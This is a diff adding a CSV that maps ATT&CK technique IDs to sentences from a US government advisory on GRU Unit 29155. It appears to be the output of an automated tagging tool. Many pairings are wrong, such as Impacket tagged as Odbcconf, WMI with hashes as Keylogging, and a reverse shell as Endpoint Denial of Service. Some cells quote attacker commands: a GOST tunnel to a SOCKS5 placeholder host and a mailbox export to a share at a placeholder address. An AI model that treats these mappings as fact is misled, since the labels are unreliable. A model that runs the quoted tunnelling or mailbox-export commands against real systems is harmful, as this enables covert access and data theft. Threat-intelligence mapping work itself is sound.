@@ -1,0 +1,80 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1587.001,Malware,"GRU Unit 29155 cyber actors began deploying the destructive WhisperGate malware against multiple Ukrainian victim organizations as early as January 13, 2022.",0,True,True
+T1078,Valid Accounts,"Enable phishing-resistant multifactor authentication (MFA) for all externally facing account services, especially for webmail, virtual private networks (VPNs), and accounts that access critical systems.",0,True,True
+T1590.006,Network Security Appliances,"Unit 29155 cyber actors rely on non-GRU actors, including known cyber-criminals and enablers to conduct their operations.",1,True,True
+T1114,Email Collection,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",1,True,True
+T1592.002,Software,Unit 29155 expanded their tradecraft to include offensive cyber operations since at least 2020.,1,True,True
+T1590,Gather Victim Network Information,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",1,True,True
+T1560,Archive Collected Data,"Unit 29155 cyber actors’ objectives appear to include the collection of information for espionage purposes,",1,True,True
+T1595.001,Scanning IP Blocks,Unit 29155 cyber actors have been observed targeting IP ranges used within multiple government and critical infrastructure organizations.,2,True,True
+T1593,Search Open Websites/Domains,Unit 29155 cyber actors have defaced victim websites and used public website domains to post exfiltrated victim information.,2,True,True
+T1590.005,IP Addresses,Unit 29155 cyber actors have been observed targeting IP ranges used within multiple government and critical infrastructure organizations.,2,True,True
+T1590.006,Network Security Appliances,"To date, the FBI has observed more than 14,000 instances of domain scanning across at least 26 NATO members and several additional European Union (EU) countries.",2,True,True
+T1596.002,WHOIS,Unit 29155 cyber actors have defaced victim websites and used public website domains to post exfiltrated victim information.,2,True,True
+T1590,Gather Victim Network Information,Unit 29155 cyber actors have been observed targeting IP ranges used within multiple government and critical infrastructure organizations.,2,True,True
+T1596.005,Scan Databases,Note: Use of these tools should not be attributed as malicious without analytical evidence to support threat actor activity.,2,True,False
+T1589.002,Email Addresses,Unit 29155 cyber actors have defaced victim websites and used public website domains to post exfiltrated victim information.,2,True,True
+T1592.002,Software,The following are publicly available tools these cyber actors have used for scanning and vulnerability exploit efforts.,2,True,True
+T1597.001,Threat Intel Vendors,"Note: Cybersecurity companies have different methods of tracking and attributing cyber actors, and this may not be a 1:1 correlation to the U.S. Government’s understanding for all activity related to these groupings.",2,True,True
+T1595.002,Vulnerability Scanning,"Acunetix: Unit 29155 cyber actors leveraged both Acunetix and Nmap to identify open ports, services, and vulnerabilities for networks.",3,True,False
+T1595.002,Vulnerability Scanning,"Acunetix vulnerability scanning tool has been used for gathering information on potential vulnerabilities such as blind cross-site scripting,",3,True,True
+T1190,Exploit Public-Facing Application,"As the cyber actors perform reconnaissance on victim networks and discover vulnerabilities within victim web servers or machines, they obtain CVE exploit scripts from GitHub repositories and use them against victim infrastructure.",3,True,False
+T1587.004,Exploits,"Once active devices are found, Unit 29155 cyber actors look for vulnerabilities to exploit.",3,True,True
+T1587.004,Exploits,"Unit 29155 cyber actors have exploited the following CVEs for initial access,",3,True,False
+T1654,Log Enumeration,"Unit 29155 cyber actors have used infrastructure configured with OpenVPN configuration over port 1194, and in some instances, to perform Active Directory (AD) enumeration.",3,True,True
+T1218.008,Odbcconf,Adminer in combination with Impacket and ldapdomaindump were tools used for gathering information on AD.,3,True,True
+T1584.004,Server,Unit 29155 cyber actors used Shodan to identify hosts with a specific set of vulnerabilities or device types.,3,True,False
+T1583.004,Server,Unit 29155 cyber actors used Shodan to identify hosts with a specific set of vulnerabilities or device types.,3,True,False
+T1568,Dynamic Resolution,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,3,True,True
+T1590.006,Network Security Appliances,Unit 29155 cyber actors used MASSCAN and Nmap to discover other machines once inside victim networks.,3,True,True
+T1078,Valid Accounts,Unit 29155 cyber actors commonly maintain accounts on dark web forums;,4,True,False
+T1568,Dynamic Resolution,Unit 29155 cyber actors use VPNs to anonymize their operational activity.,4,True,False
+T1056.003,Web Portal Capture,Attempts are then made to perform remote command execution via web to vulnerable IP cameras;,4,True,True
+T1584.004,Server,Unit 29155 cyber actors exploited CVE-2021-33044 and CVE-2021- 33045 on Dahua IP cameras to bypass identity authentication.,4,True,True
+T1583.004,Server,Unit 29155 cyber actors exploited CVE-2021-33044 and CVE-2021- 33045 on Dahua IP cameras to bypass identity authentication.,4,True,True
+T1583.005,Botnet,Unit 29155 actors and their cyber-criminal affiliates commonly maintain accounts on dark web forums; this has provided the opportunity to obtain various hacker tools such as malware and malware loaders like Raspberry Robin and SaintBot.,4,True,True
+T1590.006,Network Security Appliances,"Unit 29155 cyber actors have used Shodan to scan for Internet of Things (IoT) devices,",4,True,True
+T1056.004,Credential API Hooking,obtaining NT hashes via Server Message Block (SMB) using smbclient,5,True,True
+T1056.003,Web Portal Capture,executing commands via ProxyChains,5,True,False
+T1056.001,Keylogging,executing Windows Management Instrumentation (WMI) with hashes,5,True,True
+T1592.004,Client Configurations,obtaining domain credentials,5,True,False
+T1595.001,Scanning IP Blocks,making web requests with resources i.php and tunnel.jsp,5,True,True
+T1070.007,Clear Network Connection History and Configurations,clearing network connection history and configurations,5,True,False
+T1003,OS Credential Dumping,obtaining domain credentials,5,True,False
+T1110.002,Password Cracking,su-bruteforce to brute force a selected user using the su command,5,True,True
+T1602.002,Network Device Configuration Dump,accessing internal network shares,5,True,False
+T1218.003,CMSTP,using smbclient via ProxyChains to access internal network shares,5,True,False
+T1056.003,Web Portal Capture,executing commands via ProxyChains,5,True,False
+T1592.004,Client Configurations,obtaining domain credentials,5,True,False
+T1659,Content Injection,"Through the Wire is a proof of concept[14] exploit for CVE-2022-26134, an OGNL injection vulnerability allowing an unauthenticated user to execute arbitrary code on a Confluence Server or Data Center instance.",6,True,True
+T1190,Exploit Public-Facing Application,"Through the Wire is a proof of concept[14] exploit for CVE-2022-26134, an OGNL injection vulnerability allowing an unauthenticated user to execute arbitrary code on a Confluence Server or Data Center instance.",6,True,True
+T1587.004,Exploits,"Through the Wire is a proof of concept[14] exploit for CVE-2022-26134, an OGNL injection vulnerability allowing an unauthenticated user to execute arbitrary code on a Confluence Server or Data Center instance.",6,True,True
+T1650,Acquire Access,Cyber actors targeted victims’ Microsoft Outlook Web Access (OWA) infrastructure with password spraying to obtain valid usernames and passwords,6,True,True
+T1595.001,Scanning IP Blocks,Cyber actors initiated Nmap scans on localized web servers,6,True,True
+T1595.002,Vulnerability Scanning,Cyber actors initiated Nmap scans on localized web servers,6,True,True
+T1210,Exploitation of Remote Services,The script secretsdump.py from the Impacket framework was used to obtain domain credentials,6,True,True
+T1584.004,Server,Cyber actors used GO Simple Tunnel (GOST) (MD5: 896e0f54fc67d72d94b40d7885f10c51) for 30 days within one incident and against additional victims on various occasions,6,True,True
+T1583.004,Server,Cyber actors used GO Simple Tunnel (GOST) (MD5: 896e0f54fc67d72d94b40d7885f10c51) for 30 days within one incident and against additional victims on various occasions,6,True,True
+T1499,Endpoint Denial of Service,A reverse shell over HTTPS was used to communicate over listening host on port 8081,6,True,True
+T1659,Content Injection,"Through the Wire is a proof of concept[14] exploit for CVE-2022-26134, an OGNL injection vulnerability allowing an unauthenticated user to execute arbitrary code on a Confluence Server or Data Center instance.",6,True,True
+T1650,Acquire Access,"Cyber actors performed lateral movement from compromised web servers to exploit a corporate Microsoft Windows network, commonly using psexec.py from the Impacket framework",6,True,True
+T1595.001,Scanning IP Blocks,observed from victim to actor infrastructure via the following ports:  1234  1851  43221  443  4444  4688  5432  8080  8081  8082  8084  8085  8088  8089  8090  8443  8487  8888,7,True,True
+T1571,Non-Standard Port,observed from victim to actor infrastructure via the following ports:  1234  1851  43221  443  4444  4688  5432  8080  8081  8082  8084  8085  8088  8089  8090  8443  8487  8888,7,True,True
+T1090,Proxy,"reGeorg or Neo-reGeorg to set up a proxy to tunnel network traffic following compromise of a victim website, as well as use of ProxyChains to run Nmap within the network.",7,True,True
+T1592.004,Client Configurations,ProxyChains—a tool used to route internal traffic through a series of proxies —has been used to provide further anonymity and modify system configuration to force Page 9 of 36 | Product ID: AA24-249A FBI | CISA | NSA | et. al TLP:CLEAR TLP:CLEAR network traffic through chains of SOCKS5 proxies and,7,True,True
+T1590.002,DNS,"1. Using Domain Name System (DNS) tunneling tools, such as dnscat/2 and Iodine, to tunnel IPv4 network traffic . For example, Iodine was used to tunnel data via dns.test658324901domain.me.",7,True,True
+T1584,Compromise Infrastructure,reGeorg or Neo-reGeorg to set up a proxy to tunnel network traffic following compromise of a victim website,7,True,True
+T1592,Gather Victim Host Information,ProxyChains—a tool used to route internal traffic through a series of proxies —has been used to provide further anonymity and modify system configuration to force Page 9 of 36 | Product ID: AA24-249A FBI | CISA | NSA | et. al TLP:CLEAR TLP:CLEAR network traffic through chains of SOCKS5 proxies and,7,True,True
+T1090.003,Multi-hop Proxy,ProxyChains—a tool used to route internal traffic through a series of proxies —has been used to provide further anonymity and modify system configuration to force Page 9 of 36 | Product ID: AA24-249A FBI | CISA | NSA | et. al TLP:CLEAR TLP:CLEAR network traffic through chains of SOCKS5 proxies and,7,True,True
+T1590.005,IP Addresses,observed from victim to actor infrastructure via the following ports:  1234  1851  43221  443  4444  4688  5432  8080  8081  8082  8084  8085  8088  8089  8090  8443  8487  8888,7,True,True
+T1583.004,Server,ProxyChains—a tool used to route internal traffic through a series of proxies —has been used to provide further anonymity and modify system configuration to force Page 9 of 36 | Product ID: AA24-249A FBI | CISA | NSA | et. al TLP:CLEAR TLP:CLEAR network traffic through chains of SOCKS5 proxies and,7,True,True
+T1037.004,RC Scripts,PWD=/tmp/.ICE-unix HOME=/ RC_PID=33980 ./java –L rtcp://0.0.0.0:13381/127.0.0.1:13338 -F socks5://{IP Address}:7896,8,True,True
+T1140,Deobfuscate/Decode Files or Information,Script (Base64 Decoded) Command Purpose,8,True,True
+T1567.003,Exfiltration to Text Storage Sites,"In several instances, analysis identified Unit 29155 cyber actors compressing victim data (e.g., the entire filesystem, select file system artifacts or user data, and/or database dumps) to send back to their infrastructure.",8,True,True
+T1205.002,Socket Filters,PWD=/tmp/.ICE-unix HOME=/ RC_PID=33980 ./java –L rtcp://0.0.0.0:13381/127.0.0.1:13338 -F socks5://{IP Address}:7896,8,True,True
+T1584.004,Server,Modifying .php scripts to manipulate server-side operations,8,True,True
+T1070.008,Clear Mailbox Data,powershell New-MailboxExportRequest – Mailbox <resource> – FilePath `\{IP Address}\,8,True,False
+T1070.009,Clear Persistence,Modifying .php scripts to manipulate server-side operations,8,True,True
+T1070.007,Clear Network Connection History and Configurations,Modifying .php scripts to manipulate server-side operations,8,True,True
+T1583.004,Server,Modifying .php scripts to manipulate server-side operations,8,True,True
+T1036.009,Break Process Trees,if (isset($ POST [,8,True,True
